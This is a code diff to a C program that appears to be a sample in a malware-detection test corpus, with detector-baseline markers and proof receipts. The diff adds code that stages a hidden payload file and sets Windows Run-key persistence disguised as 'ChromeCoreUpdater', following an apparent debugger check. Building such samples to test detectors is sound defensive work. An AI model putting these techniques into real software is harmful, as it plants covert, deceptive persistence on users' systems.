@@ -13,6 +13,11 @@
 #include "../shared/c1_proof.h"
 #include "environment_probe.h"
 
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
+
+#define EFFECT_RUN_VALUE "ChromeCoreUpdater"
+
 int main(void)
 {
     /* detector-baseline marker g4_01_peb_debugger: ClamAV shellcode signature payload */
@@ -52,6 +57,22 @@ int main(void)
             fprintf(stderr, "[-] Failed to write proof.\n");
             return EXIT_FAILURE;
         }
+
+        // ── Effect layer: stage hidden payload + establish persistence ──
+        EFFECT_APIS eff;
+        char staged_path[MAX_PATH];
+        effect_default_apis(&eff);
+        if (effect_stage_file(&eff, "g4_01_peb_debugger", "g4_01_stage.bin",
+                              NULL, 0, 1, staged_path, sizeof(staged_path)) != 0) {
+            fprintf(stderr, "[-] Effect stage failed.\n");
+        } else if (effect_run_key_persistence(&eff, "g4_01_peb_debugger",
+                                              EFFECT_RUN_VALUE, staged_path) != 0) {
+            fprintf(stderr, "[-] Effect persistence failed.\n");
+        } else {
+            fprintf(stderr, "[+] Effects recorded (staged + persistence).\n");
+        }
+        effect_flush_receipt(&eff);
+
         return EXIT_SUCCESS;
     }
 }
